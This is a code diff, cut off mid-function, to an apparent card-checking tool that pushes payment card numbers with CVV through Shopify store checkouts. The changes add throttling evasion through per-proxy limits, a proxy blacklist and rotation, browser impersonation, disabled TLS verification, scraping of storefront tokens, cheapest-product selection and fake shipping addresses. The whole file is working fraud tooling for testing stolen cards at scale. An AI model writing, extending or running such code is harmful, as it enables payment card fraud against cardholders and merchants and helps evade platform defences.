@@ -137,8 +137,182 @@ def _is_persisted_stale(text):
 # ═══════════════════════════════════════════════════════════════════════
 # Tunables
 # ═══════════════════════════════════════════════════════════════════════
-MIN_PRICE          = 0.20
+MIN_PRICE          = 0.01
 SESSION_TIMEOUT    = 25
+
+# ── Global concurrency limiter ──
+# Flask runs threaded; without a cap, a mass-check burst fires many
+# simultaneous requests at Shopify from the same source IP, and Shopify
+# rate-limits/throttles it → every in-flight request fails (PROXY_BLOCKED /
+# UNKNOWN / GENERIC_ERROR). Capping concurrent full card flows keeps the
+# per-IP request rate under Shopify's threshold so each still completes.
+_MAX_CONCURRENT_CHECKS = int(os.environ.get("MAX_CONCURRENT_CHECKS", "4"))
+_CHECK_SEMAPHORE = threading.BoundedSemaphore(_MAX_CONCURRENT_CHECKS)
+
+# Per-proxy-IP limiter: Shopify rate-limits by IP. If the same proxy carries
+# many concurrent checks, that IP gets throttled and every request through
+# it fails. Cap concurrent checks *per proxy* so each distinct proxy IP only
+# handles 1 at a time (queue the rest) — total throughput then scales with
+# the number of distinct proxies, exactly like the bot's proxy pool.
+_MAX_PER_PROXY = int(os.environ.get("MAX_PER_PROXY", "1"))
+_PROXY_SEMS = {}
+_PROXY_SEMS_LOCK = threading.Lock()
+
+
+def _proxy_sem(proxy_key):
+    with _PROXY_SEMS_LOCK:
+        sem = _PROXY_SEMS.get(proxy_key)
+        if sem is None:
+            sem = threading.BoundedSemaphore(_MAX_PER_PROXY)
+            _PROXY_SEMS[proxy_key] = sem
+        return sem
+
+
+# ── Per-proxy health blacklist (per session/process) ──
+# Once a proxy IP shows a throttle/block/no-token signal, retrying that same
+# IP just fails again (Shopify keeps it throttled for a while). Blacklist it
+# for a cooldown window so the caller returns "PROXY_BLOCKED" instantly and the
+# bot rotates to a FRESH IP instead of dragging a burnt one across the timeout.
+_PROXY_DEAD_UNTIL = {}
+_PROXY_DEAD_LOCK = threading.Lock()
+_PROXY_COOLDOWN_S = int(os.environ.get("PROXY_COOLDOWN_S", "180"))
+
+
+def _proxy_mark_dead(proxy_key):
+    if not proxy_key or proxy_key == "__direct__":
+        return
+    with _PROXY_DEAD_LOCK:
+        _PROXY_DEAD_UNTIL[proxy_key] = time.time() + _PROXY_COOLDOWN_S
+
+
+def _proxy_is_dead(proxy_key):
+    if not proxy_key or proxy_key == "__direct__":
+        return False
+    with _PROXY_DEAD_LOCK:
+        until = _PROXY_DEAD_UNTIL.get(proxy_key)
+        if until and time.time() < until:
+            return True
+        if until:
+            _PROXY_DEAD_UNTIL.pop(proxy_key, None)
+        return False
+
+# ── Storefront GraphQL sortKey "cheapest" fetch config ──
+MIN_VARIANT_PRICE   = 0.01
+SORTKEY_MIN_DELAY   = 1.5
+SORTKEY_MAX_DELAY   = 3.0
+
+
+def _numeric_variant_id(value):
+    if value is None:
+        return None
+    vid = str(value).strip().split("/")[-1].split("?")[0]
+    return vid if vid.isdigit() else None
+
+
+def _make_ssl_ctx():
+    import ssl
+    ctx = ssl.create_default_context()
+    ctx.check_hostname = False
+    ctx.verify_mode = ssl.CERT_NONE
+    return ctx
+
+
+async def safe_delay():
+    await asyncio.sleep(random.uniform(SORTKEY_MIN_DELAY, SORTKEY_MAX_DELAY))
+
+
+async def fetch_cheapest_via_sortkey(domain, proxy=None, target_variant_id=None):
+    """Fetch the cheapest purchasable variant via the Storefront GraphQL API
+    sorted by price ascending (fast single request). Returns a candidate dict
+    or None."""
+    import aiohttp
+    if not domain.startswith('http'):
+        domain = "https://" + domain
+    q = """
+    query CheapestProducts($first: Int!) {
+        products(first: $first, sortKey: PRICE, reverse: false) {
+            edges { node { handle variants(first: 100) { edges { node {
+                id priceV2 { amount currencyCode } availableForSale requiresShipping
+            }}}}}}}"""
+    headers = {
+        'Content-Type': 'application/json', 'Accept': 'application/json',
+        'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36',
+        'Origin': domain, 'Referer': domain + '/',
+    }
+    data = None
+    try:
+        connector = aiohttp.TCPConnector(ssl=_make_ssl_ctx(), limit=1, limit_per_host=1)
+        timeout = aiohttp.ClientTimeout(total=20)
+        async with aiohttp.ClientSession(connector=connector, timeout=timeout) as session:
+            await safe_delay()
+
+            async def _post(storefront_token=None):
+                gh = dict(headers)
+                if storefront_token:
+                    gh['X-Shopify-Storefront-Access-Token'] = storefront_token
+                try:
+                    async with session.post(
+                        f"{domain}/api/2024-01/graphql.json",
+                        json={'query': q, 'variables': {'first': 100}},
+                        headers=gh, proxy=proxy, timeout=timeout,
+                    ) as resp:
+                        if resp.status != 200:
+                            return {}
+                        return await resp.json(content_type=None)
+                except Exception:
+                    return {}
+
+            data = await _post(None)
+            edges = (data.get('data', {}).get('products', {}) or {}).get('edges', []) or []
+            if data.get('errors') or not edges:
+                storefront_token = None
+                try:
+                    async with session.get(domain + '/', headers=headers, proxy=proxy, timeout=12) as home:
+                        html = await home.text()
+                    for marker in ('"storefrontAccessToken":"', 'storefrontAccessToken":"', 'X-Shopify-Storefront-Access-Token', 'storefront-access-token', '"accessToken":"'):
+                        val = extract_between(html, marker, '"')
+                        if val and len(val) > 8:
+                            storefront_token = val.strip().strip('"').strip("'")
+                            break
+                except Exception:
+                    storefront_token = None
+                if storefront_token:
+                    data = await _post(storefront_token)
+                    edges = (data.get('data', {}).get('products', {}) or {}).get('edges', []) or []
+    except Exception:
+        return None
+    if not data or data.get('errors'):
+        return None
+    edges = (data.get('data', {}).get('products', {}) or {}).get('edges', []) or []
+    cheapest, cheapest_price, target = None, float('inf'), None
+    for edge in edges:
+        node = edge.get('node', {}) or {}
+        handle = node.get('handle', '')
+        for v in (node.get('variants', {}) or {}).get('edges', []) or []:
+            vn = v.get('node', {}) or {}
+            if vn.get('availableForSale') is not True:
+                continue
+            vid = _numeric_variant_id(vn.get('id'))
+            if not vid:
+                continue
+            try:
+                price = float((vn.get('priceV2') or {}).get('amount', '0'))
+            except (ValueError, TypeError):
+                continue
+            if price < MIN_VARIANT_PRICE:
+                continue
+            entry = {
+                'site': domain, 'price': f"{price:.2f}",
+                'variant_id': vid, 'handle': handle,
+                'link': f"{domain}/products/{handle}",
+                'requires_shipping': bool(vn.get('requiresShipping', True)),
+            }
+            if target_variant_id and vid == _numeric_variant_id(target_variant_id):
+                target = entry
+                continue
+            if price < cheapest_price:
+                cheapest_price, cheapest = price, entry
+    return target if target_variant_id else cheapest
 VAULT_TIMEOUT      = 12
 RECEIPT_POLL_MAX   = 5
 RECEIPT_POLL_DELAY = 1.0
@@ -157,6 +331,65 @@ C2C = {
     "SGD": "SG", "CNY": "CN", "AUD": "AU", "NZD": "NZ", "BRL": "BR",
     "MXN": "MX", "EUR": "DE",
 }
+
+# ── Currency → USD conversion ─────────────────────────────────────────
+# Rates are USD per 1 unit of the listed currency. Fallback rates used if
+# the live fetch fails; live rates are fetched+cached for RATE_TTL seconds.
+_FX_FALLBACK = {
+    "USD": 1.0, "INR": 0.0120, "CAD": 0.73, "GBP": 1.27, "EUR": 1.08,
+    "AUD": 0.66, "NZD": 0.60, "AED": 0.272, "HKD": 0.128, "CHF": 1.12,
+    "THB": 0.028, "JPY": 0.0064, "KRW": 0.00073, "SGD": 0.745, "CNY": 0.138,
+    "BRL": 0.20, "MXN": 0.058, "PLN": 0.25, "CZK": 0.043, "RON": 0.22,
+    "DKK": 0.145, "SEK": 0.095, "NOK": 0.093, "TRY": 0.029, "ZAR": 0.055,
+}
+_FX_CACHE = {"rates": dict(_FX_FALLBACK), "ts": 0.0, "live": False}
+_FX_TTL = 3600.0
+_FX_LOCK = threading.Lock()
+
+
+def _refresh_fx_rates():
+    """Fetch live USD-based rates (open.er-api.com), cache _FX_TTL seconds."""
+    now = time.time()
+    with _FX_LOCK:
+        if now - _FX_CACHE["ts"] < _FX_TTL:
+            return
+    try:
+        import urllib.request
+        req = urllib.request.Request(
+            "https://open.er-api.com/v6/latest/USD",
+            headers={"User-Agent": "Mozilla/5.0"})
+        data = json.loads(urllib.request.urlopen(req, timeout=6).read())
+        rates = data.get("rates") or {}
+        if data.get("result") == "success" and rates.get("INR"):
+            # API returns USD->X; invert to "USD per 1 unit" for our table.
+            inv = {c: (1.0 / r) for c, r in rates.items() if r}
+            inv["USD"] = 1.0
+            with _FX_LOCK:
+                _FX_CACHE["rates"] = {**_FX_FALLBACK, **inv}
+                _FX_CACHE["ts"] = now
+                _FX_CACHE["live"] = True
+    except Exception as e:
+        print(f"[fx] ⚠️ live rate fetch failed: {str(e)[:60]}")
+        with _FX_LOCK:
+            _FX_CACHE["ts"] = now  # back off until next TTL
+
+
+def to_usd(amount, currency):
+    """Convert amount in `currency` to USD. Returns (usd_amount, rate, live)."""
+    try:
+        amt = float(str(amount).replace(",", ""))
+    except (ValueError, TypeError):
+        return 0.0, 1.0, _FX_CACHE["live"]
+    cur = (currency or "USD").upper()
+    if cur == "USD":
+        return round(amt, 2), 1.0, True
+    _refresh_fx_rates()
+    with _FX_LOCK:
+        rate = _FX_CACHE["rates"].get(cur) or _FX_FALLBACK.get(cur)
+        live = _FX_CACHE["live"]
+    if not rate:
+        return round(amt, 2), 1.0, live
+    return round(amt * rate, 2), round(rate, 6), live
 
 SHOPIFY_PAYMENTS_COUNTRIES = {
     "US", "CA", "GB", "IE", "AU", "NZ",
@@ -230,104 +463,104 @@ book = {
 
 BROWSER_PROFILES = [
     {"ua": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/153.0.0.0 Safari/537.36",
-     "impersonate": "chrome131",
+     "impersonate": "chrome150",
      "sec_ch_ua": '"Brave";v="153", "Not_A Brand";v="8", "Chromium";v="153"',
      "platform": '"Windows"', "mobile": "?0"},
     {"ua": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/153.0.0.0 Safari/537.36",
-     "impersonate": "chrome131",
+     "impersonate": "chrome150",
      "sec_ch_ua": '"Chromium";v="153", "Not_A Brand";v="8", "Google Chrome";v="153"',
      "platform": '"Windows"', "mobile": "?0"},
     {"ua": "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/152.0.0.0 Safari/537.36",
-     "impersonate": "chrome131",
+     "impersonate": "chrome150",
      "sec_ch_ua": '"Chromium";v="152", "Not_A Brand";v="8", "Google Chrome";v="152"',
      "platform": '"macOS"', "mobile": "?0"},
     {"ua": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
-     "impersonate": "chrome131",
+     "impersonate": "chrome150",
      "sec_ch_ua": '"Chromium";v="131", "Google Chrome";v="131", "Not_A Brand";v="24"',
      "platform": '"Windows"', "mobile": "?0"},
     {"ua": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
-     "impersonate": "chrome131",
+     "impersonate": "chrome150",
      "sec_ch_ua": '"Chromium";v="131", "Google Chrome";v="131", "Not_A Brand";v="24"',
      "platform": '"Linux"', "mobile": "?0"},
 ]
 
 
 def parse_proxy(proxy_str):
-    if not proxy_str: return None
-    proxy_str = proxy_str.strip()
-    if not proxy_str: return None
+    """Normalize supported proxies; reject unsupported schemes and lists."""
+    if proxy_str is None:
+        return None
+    raw = str(proxy_str).strip().strip("'\"")
+    if not raw or "," in raw:
+        return None
 
-    KNOWN_SCHEMES = ('http', 'https', 'socks4', 'socks4a', 'socks5', 'socks5h')
-    
-    # 1. Check if scheme is already present (e.g. http://, socks5://)
-    lower = proxy_str.lower()
-    if '://' in lower:
-        scheme = lower.split('://', 1)[0]
-        if scheme in KNOWN_SCHEMES:
-            return proxy_str
-        # If it has a weird scheme like ftp://, we force http://
-        proxy_str = proxy_str.split('://', 1)[1]
+    scheme = "http"
+    scheme_match = re.match(r"^([a-zA-Z][a-zA-Z0-9+.\-]*)://", raw)
+    if scheme_match:
+        scheme = scheme_match.group(1).lower()
+        if scheme not in ("http", "https", "socks5"):
+            return None
+        raw = raw[scheme_match.end():]
+    raw = raw.strip()
+    if not raw or "," in raw:
+        return None
 
-    # 2. Check for user:pass@host:port
-    if '@' in proxy_str:
-        creds, hostpart = proxy_str.split('@', 1)
-        user, _, pwd = creds.partition(':')
-        
-        # Check if scheme is at the end: host:port:user:pass:socks5
-        # (unlikely with @, but possible if messily formatted)
-        hp_parts = hostpart.split(':')
-        scheme = 'http'
-        if len(hp_parts) >= 3 and hp_parts[-1].lower() in KNOWN_SCHEMES:
-            scheme = hp_parts[-1].lower()
-            hostpart = ':'.join(hp_parts[:-1])
-            
-        if pwd:
-            return f"{scheme}://{user}:{pwd}@{hostpart}"
-        return f"{scheme}://{user}@{hostpart}"
+    from urllib.parse import quote
 
-    # 3. Split by colons for everything else
-    parts = proxy_str.split(':')
-    
-    # Check if scheme is at the beginning: socks5:host:port:user:pass
-    if len(parts) >= 2 and parts[0].lower() in KNOWN_SCHEMES:
-        scheme = parts[0].lower()
-        r = parts[1:]
-        if len(r) == 4: return f"{scheme}://{r[2]}:{r[3]}@{r[0]}:{r[1]}"
-        if len(r) > 4:  return f"{scheme}://{r[2]}:{':'.join(r[3:])}@{r[0]}:{r[1]}"
-        if len(r) == 2: return f"{scheme}://{r[0]}:{r[1]}"
-        if len(r) == 1: return f"{scheme}://{r[0]}"
-        
-    # Check if scheme is at the end: host:port:user:pass:socks5
-    if len(parts) >= 5 and parts[-1].lower() in KNOWN_SCHEMES:
-        scheme = parts[-1].lower()
-        host, port = parts[0], parts[1]
-        user = parts[2]
-        pwd = ':'.join(parts[3:-1])
-        return f"{scheme}://{user}:{pwd}@{host}:{port}"
+    def _auth(user, password):
+        return f"{quote(user, safe='')}:{quote(password, safe='')}"
 
-    # Standard: host:port:user:pass
-    if len(parts) == 4:
-        host, port, user, pwd = parts
-        return f"http://{user}:{pwd}@{host}:{port}"
-        
-    # Standard: host:port:user (no pass)
-    if len(parts) == 3:
-        host, port, user = parts
-        return f"http://{user}@{host}:{port}"
+    def _valid_port(port):
+        try:
+            return str(port).isdigit() and 1 <= int(port) <= 65535
+        except (ValueError, TypeError):
+            return False
 
-    # Standard: host:port
+    if "@" in raw:
+        auth, hostport = raw.rsplit("@", 1)
+        auth = auth.strip().strip("/")
+        hostport = hostport.strip().strip("/")
+        if not hostport or ":" not in hostport:
+            return None
+        host, port = hostport.rsplit(":", 1)
+        if not host or not _valid_port(port) or host.lower() in ("http", "https", "socks5"):
+            return None
+        if ":" in auth:
+            user, password = auth.split(":", 1)
+        else:
+            user, password = auth, ""
+        return f"{scheme}://{_auth(user, password)}@{host}:{port}"
+
+    if " " in raw:
+        sp_parts = raw.split()
+        if len(sp_parts) == 4:
+            user, password, host, port = sp_parts
+            if not host or not _valid_port(port) or host.lower() in ("http", "https", "socks5"):
+                return None
+            return f"{scheme}://{_auth(user, password)}@{host}:{port}"
+        if len(sp_parts) == 2:
+            host, port = sp_parts
+            if not host or not _valid_port(port) or host.lower() in ("http", "https", "socks5"):
+                return None
+            return f"{scheme}://{host}:{port}"
+        return None
+
+    parts = raw.strip("/").split(":")
     if len(parts) == 2:
         host, port = parts
-        return f"http://{host}:{port}"
-
-    # Fallback for weird lengths: assume it's host:port with a long password
-    if len(parts) > 4:
-        host, port, user = parts[0], parts[1], parts[2]
-        pwd = ':'.join(parts[3:])
-        return f"http://{user}:{pwd}@{host}:{port}"
-
-    # Last resort
-    return f"http://{proxy_str}"
+        if not host or not _valid_port(port) or host.lower() in ("http", "https", "socks5"):
+            return None
+        return f"{scheme}://{host}:{port}"
+    if len(parts) == 4:
+        if parts[1].isdigit():
+            host, port, user, password = parts
+        elif parts[3].isdigit():
+            user, password, host, port = parts
+        else:
+            return None
+        if not host or not _valid_port(port) or host.lower() in ("http", "https", "socks5"):
+            return None
+        return f"{scheme}://{_auth(user, password)}@{host}:{port}"
+    return None
 
 
 # ═══════════════════════════════════════════════════════════════════════
@@ -483,6 +716,30 @@ def is_waf_block(text):
         '"code":1015', '"code": 1015',
         '"access denied"',
     ))
+
+
+def looks_like_block_or_throttle(text):
+    """True if `text` is an HTML/blocked/throttled page served where JSON or
+    a real checkout page was expected. These are IP/rate-limit responses
+    (Shopify throttling, WAF, empty), NOT card verdicts — so the caller
+    must rotate proxy (return 'PROXY_BLOCKED') instead of reporting an error.
+    Broader than is_waf_block(): also catches Shopify's own rate-limit /
+    'something went wrong' / empty-body pages that aren't Cloudflare."""
+    if text is None: return True
+    t = text.strip()
+    if not t: return True
+    lower = t.lower()
+    if is_waf_block(t): return True
+    if t.startswith("<") or "<!doctype" in lower or "<html" in lower:
+        return True
+    if any(x in lower for x in (
+        "too many requests", "rate limit", "rate-limit", "throttl",
+        "something went wrong", "service unavailable", "temporarily unavailable",
+        "access denied", "request blocked", "unusual traffic",
+        "please try again", "try again later", "error code: 429", "error 429",
+    )):
+        return True
+    return False
 
 
 def is_captcha_required(text):
@@ -690,6 +947,14 @@ def _cc_bin(cc):
     return digits[:8] if len(digits) >= 8 else None
 
 
+def _safe_poll_seconds(val, default=2.0):
+    try:
+        f = float(val)
+        return f if f > 0 else default
+    except (TypeError, ValueError):
+        return default
+
+
 def _gen_attempt_token(source_id):
     alphabet = string.ascii_lowercase + string.digits
     return f"{source_id}-{''.join(secrets.choice(alphabet) for _ in range(11))}"
@@ -887,6 +1152,14 @@ def pick_addr(currency):
         e = _gen_us_addr()
         print(f"[address] 🎯 picked US (currency={currency})")
         return e
+    # Currency has an address book but its country isn't a Shopify-Payments
+    # country (e.g. INR -> IN). Still MATCH the presentment currency by using
+    # the geo-correct address; otherwise the buyer identity mismatches.
+    if cc and cc in book:
+        e = random.choice(book[cc]).copy()
+        e["countryCode"] = cc
+        print(f"[address] 🎯 picked {cc} (currency={currency}, non-gateway)")
+        return e
     for cur, c in C2C.items():
         if cur == currency and c in book and c in SHOPIFY_PAYMENTS_COUNTRIES:
             e = random.choice(book[c]).copy()
@@ -966,20 +1239,16 @@ async def detect_currency_via_cartjs(session, domain, proxy, profile):
 
 
 async def detect_store_currency(session, domain, proxy, profile):
-    tasks = [
-        asyncio.create_task(detect_currency_via_cartjs(session, domain, proxy, profile)),
-        asyncio.create_task(detect_currency_via_meta(session, domain, proxy, profile)),
-    ]
-    try:
-        for coro in asyncio.as_completed(tasks):
-            try:
-                r = await coro
-                if isinstance(r, str) and r:
-                    for t in tasks:
-                        if not t.done(): t.cancel()
-                    return r
-            except Exception: continue
-    except Exception: pass
+    # meta.json reports the shop's PRIMARY currency; cart.js reflects the
+    # buyer's GEO session and can disagree (e.g. meta=USD / cart=INR from
+    # a datacenter IP). Prefer meta.json, fall back to cart.js.
+    for detector in (detect_currency_via_meta, detect_currency_via_cartjs):
+        try:
+            r = await detector(session, domain, proxy, profile)
+            if isinstance(r, str) and r:
+                return r
+        except Exception:
+            continue
     return "USD"
 
 
@@ -998,58 +1267,6 @@ async def probe_cart_requires_shipping(session, domain, proxy, profile):
     return True
 
 
-async def fetch_cheapest_candidate(session, domain, profile, proxy):
-    endpoints = [
-        f"{domain}/products.json",
-        f"{domain}/collections/all/products.json",
-    ]
-    for base_url in endpoints:
-        best, best_price = None, float("inf")
-        for page in range(1, 3):
-            try:
-                r = await session.get(base_url,
-                                      params={"limit": 250, "page": page},
-                                      headers=_probe_headers(profile, domain),
-                                      proxy=proxy, timeout=15)
-            except Exception as e:
-                print(f"[candidates] request error {base_url}: {str(e)[:100]}")
-                break
-            if r.status_code in (400, 403, 404):
-                print(f"[candidates] {base_url} → {r.status_code} (trying next endpoint)")
-                break
-            if r.status_code != 200:
-                print(f"[candidates] {base_url} HTTP {r.status_code}")
-                break
-            try:
-                items = (r.json() or {}).get("products", [])
-            except Exception:
-                break
-            if not items:
-                break
-            for prod in items:
-                handle = prod.get("handle", "")
-                for v in prod.get("variants", []):
-                    if not v.get("available"):
-                        continue
-                    try:
-                        price = float(v.get("price", "0"))
-                    except (ValueError, TypeError):
-                        continue
-                    if price < MIN_PRICE or price >= best_price:
-                        continue
-                    best_price = price
-                    best = {
-                        "variant_id": str(v.get("id", "")),
-                        "price": f"{price:.2f}",
-                        "handle": handle,
-                        "requires_shipping": v.get("requires_shipping", True),
-                    }
-            if best:
-                print(f"[candidates] ✅ cheapest {best['variant_id']} @ {best['price']} (via {base_url})")
-                return best
-    return None
-
-
 # ═══════════════════════════════════════════════════════════════════════
 # Storefront cart
 # ═══════════════════════════════════════════════════════════════════════
@@ -1060,14 +1277,22 @@ async def storefront_cart_add(session, domain, numeric_variant_id, quantity,
     h["accept"] = "application/json, text/javascript, */*; q=0.01"
     h["x-requested-with"] = "XMLHttpRequest"
     h["referer"] = referer or f"{domain}/"
-    try:
-        r = await session.post(f"{domain}/cart/add.js",
-                               data={"id": str(numeric_variant_id), "quantity": str(quantity),
-                                     "form_type": "product", "utf8": "✓"},
-                               headers=h, proxy=proxy, timeout=15)
-    except Exception as e:
-        print(f"[cart] ❌ {str(e)[:150]}")
-        return False, "Change Proxy"
+    r = None
+    _last_err = None
+    for _ctry in range(3):
+        try:
+            r = await session.post(f"{domain}/cart/add.js",
+                                   data={"id": str(numeric_variant_id), "quantity": str(quantity),
+                                         "form_type": "product", "utf8": "✓"},
+                                   headers=h, proxy=proxy, timeout=15)
+            break
+        except Exception as e:
+            _last_err = e
+            print(f"[cart] ❌ try{_ctry+1} {str(e)[:120]}")
+            if _ctry < 2:
+                await asyncio.sleep(0.5 + _ctry * 0.5)
+    if r is None:
+        return False, "PROXY_BLOCKED"
     if r.status_code == 422:
         try:
             err = r.json() or {}
@@ -1076,10 +1301,15 @@ async def storefront_cart_add(session, domain, numeric_variant_id, quantity,
             msg = "unavailable"
         return False, f"Cart: {msg}"
     if r.status_code != 200:
+        # 429/5xx/block = IP throttled, not a card verdict → rotate proxy.
+        if looks_like_block_or_throttle(r.text) or r.status_code in (429, 430, 500, 502, 503, 520, 521, 522, 523, 524):
+            return False, "PROXY_BLOCKED"
         return False, f"Cart failed: {r.status_code}"
     try:
         j = r.json() or {}
     except Exception:
+        if looks_like_block_or_throttle(r.text):
+            return False, "PROXY_BLOCKED"
         return False, "Cart failed: bad JSON"
 
     target_vid = str(numeric_variant_id)
@@ -1234,13 +1464,13 @@ async def _raw_http_call(session, url, params, headers, json_data, proxy, retrie
 
             if is_html:
                 print(f"[raw] ⚠️ HTML status={r.status_code} head={stripped[:120]!r}")
-                return r, "Change Proxy"
+                return r, "PROXY_BLOCKED"
 
             return r, text
         except Exception as e:
             err = str(e)
             print(f"[raw] ⚠️ network exception: {err[:150]}")
-            return None, "Change Proxy"
+            return None, "PROXY_BLOCKED"
     return last_resp, last_text
 
 
@@ -1293,11 +1523,11 @@ async def gql(session, op_name, headers, payload, proxy,
                 session, url, {"operationName": op_name}, headers,
                 {"query": raw_q, "variables": clean_vars, "operationName": op_name},
                 proxy, retries=retries)
-            if last_text and last_text != "Change Proxy":
+            if last_text and last_text != "PROXY_BLOCKED":
                 return last_resp, last_text
 
     if not last_text:
-        return last_resp, "Change Proxy"
+        return last_resp, "PROXY_BLOCKED"
     return last_resp, last_text
 
 
@@ -1311,7 +1541,7 @@ def _extract_amounts_from_seller(sp):
         "checkout_total": None, "total": None, "running": None,
         "payment_identifier": None, "payment_stable_id": None,
         "payment_due_at": None, "payment_special": None,
-        "gateway": None,
+        "gateway": None, "flexibility_terms": None,
     }
     try:
         v = (sp.get("checkoutTotal") or {}).get("value", {}).get("amount")
@@ -1340,6 +1570,9 @@ def _extract_amounts_from_seller(sp):
             out["payment_stable_id"] = pl[0].get("stableId")
             out["payment_due_at"] = pl[0].get("dueAt")
             out["payment_special"] = pl[0].get("specialInstructions")
+        pft = pay.get("paymentFlexibilityPaymentTermsTemplate")
+        if isinstance(pft, dict) and pft.get("id"):
+            out["flexibility_terms"] = pft
     except Exception: pass
     return out
 
@@ -1362,7 +1595,9 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
 
     ourl = origin
     proxy = parse_proxy(proxy_str) if proxy_str else None
-    tag = f"[{cc[:6]}|{mes}|{ano}]"
+    if proxy_str and not proxy:
+        return False, "Invalid proxy format", gateway, variant_price_fallback, currency
+    tag = f"[{mes}|{ano}]"
 
     try:
         profile = random.choice(BROWSER_PROFILES)
@@ -1379,20 +1614,42 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
                 warm_headers = build_headers(profile, ourl, for_document=True)
                 xhr_headers = build_headers(profile, ourl, for_document=False)
 
-            try:
-                await session.get(ourl, headers=warm_headers, proxy=proxy,
-                                  timeout=8, allow_redirects=True)
-                print(f"[warmup] ✅ {time.time()-t0:.2f}s root primed")
-            except Exception as e:
-                print(f"[warmup] ⚠️ {str(e)[:80]}")
-                return False, "Change Proxy", gateway, variant_price_fallback, currency
+            # Warmup. A DEAD proxy (connect refused / cannot connect /
+            # resolve / timeout) must fail FAST — retrying a dead proxy
+            # wastes ~45s per card. Only retry on transient blips. On any
+            # hard connection error we return "PROXY_BLOCKED" immediately
+            # so /sh shows it instead of hanging.
+            _warm_ok = False
+            _dead_proxy = False
+            _HARD_FAIL = ("could not connect", "connection refused",
+                          "failed to connect", "could not resolve",
+                          "resolver", "connect timeout", "timed out",
+                          "operation timed out", "connection reset",
+                          "proxy connect", "cannot connect", "ssl",
+                          "err_proxy")
+            for _wtry in range(2):
+                try:
+                    await session.get(ourl, headers=warm_headers, proxy=proxy,
+                                      timeout=8, allow_redirects=True)
+                    print(f"[warmup] ✅ {time.time()-t0:.2f}s root primed")
+                    _warm_ok = True
+                    break
+                except Exception as e:
+                    _elow = str(e).lower()
+                    print(f"[warmup] ⚠️ try{_wtry+1} {_elow[:80]}")
+                    if any(k in _elow for k in _HARD_FAIL):
+                        _dead_proxy = True
+                        break
+                    if _wtry < 1:
+                        await asyncio.sleep(0.5)
+            if not _warm_ok:
+                print(f"[warmup] ❌ proxy dead/unreachable — fail fast")
+                return False, "PROXY_BLOCKED", gateway, variant_price_fallback, currency
 
-            # 🔥 FIX: Abort if this isn't a Shopify site
-            is_shopify = await verify_shopify_store(session, ourl, proxy, profile)
-            if not is_shopify:
-                print(f"[verify] ❌ Not a Shopify store (meta.json/cart.js failed)")
-                return False, "NOT_SHOPIFY", gateway, variant_price_fallback, currency
-            print(f"[verify] ✅ Confirmed Shopify store")
+            # No NOT_SHOPIFY validation — proceed straight into the Shopify
+            # checkout payload flow for every site (non-Shopify simply fails
+            # naturally downstream).
+            print(f"[verify] ➜ payload flow (no Shopify pre-check)")
 
             if variant_id:
                 res = await asyncio.gather(detect_store_currency(session, ourl, proxy, profile),
@@ -1403,21 +1660,28 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
             else:
                 res = await asyncio.gather(
                     detect_store_currency(session, ourl, proxy, profile),
-                    fetch_cheapest_candidate(session, ourl, profile, proxy),
                     return_exceptions=True)
                 if isinstance(res[0], str) and res[0]: currency = res[0]
-                candidate = res[1] if not isinstance(res[1], Exception) else None
+                candidate = None
+                try:
+                    candidate = await fetch_cheapest_via_sortkey(ourl, proxy=proxy)
+                    if candidate:
+                        print(f"[detect] ✅ sortkey cheapest {candidate['variant_id']} @ {candidate['price']}")
+                except Exception as _ske:
+                    print(f"[detect] sortkey failed: {str(_ske)[:80]}")
                 print(f"[detect] ✅ {time.time()-t0:.2f}s currency={currency} candidate={'yes' if candidate else 'no'}")
 
             if not candidate and not variant_id:
-                return False, "<b>No Purchasable Products!</b>", gateway, "0.00", currency
+                return False, "No Valid Products", gateway, "0.00", currency
 
             browse_referer = f"{ourl}/"
 
             product_handle = candidate.get("handle", "") if candidate else (url_product_handle or "")
 
             if variant_id:
-                numeric_vid = str(variant_id).split("/")[-1]
+                numeric_vid = _numeric_variant_id(variant_id)
+                if not numeric_vid:
+                    return False, "No Valid Products", gateway, "0.00", currency
                 print(f"[candidate] using provided variant={numeric_vid}")
             else:
                 numeric_vid = candidate["variant_id"]
@@ -1440,9 +1704,22 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
 
             checkout_url, text, response = await resolve_checkout_after_cart(
                 session, ourl, cart_html, proxy, profile)
+            # Checkout page can be WAF-challenged transiently on datacenter
+            # proxies — retry the resolve up to 2 more times before declaring
+            # PROXY_BLOCKED (real block).
+            _crtry = 0
+            while (not checkout_url or not response or is_waf_block(text or "")) and _crtry < 2:
+                _crtry += 1
+                print(f"[checkout] ♻️ WAF/empty — re-resolving ({_crtry}/2)")
+                await asyncio.sleep(1.0 + _crtry)
+                try:
+                    checkout_url, text, response = await resolve_checkout_after_cart(
+                        session, ourl, cart_html, proxy, profile)
+                except Exception as _ce:
+                    print(f"[checkout] re-resolve exc {str(_ce)[:80]}")
             if not checkout_url or not response:
                 if is_waf_block(text or ""):
-                    return False, "Change Proxy", gateway, variant_price_fallback, currency
+                    return False, "PROXY_BLOCKED", gateway, variant_price_fallback, currency
                 return False, "Failed to get checkout URL", gateway, variant_price_fallback, currency
             
             checkout_origin = urlparse(checkout_url).netloc
@@ -1523,9 +1800,19 @@ async def process_card(cc, mes, ano, cvv, site_url, variant_id=None, proxy_str=N
             if "login" in checkout_url.lower():
                 return False, "Site requires login!", gateway, variant_price_fallback, currency
             if not sst:
-                if is_waf_block(text):
-                    return False, "Change Proxy", gateway, variant_price_fallback, currency
-                return False, "Failed to get SST", gateway, variant_price_fallback, currency
+                # Surface WHY there's no token (proxy throttle vs a real page
+                # issue) so it's debuggable, not a blind "PROXY_BLOCKED".
+                _low = (text or "").lower()
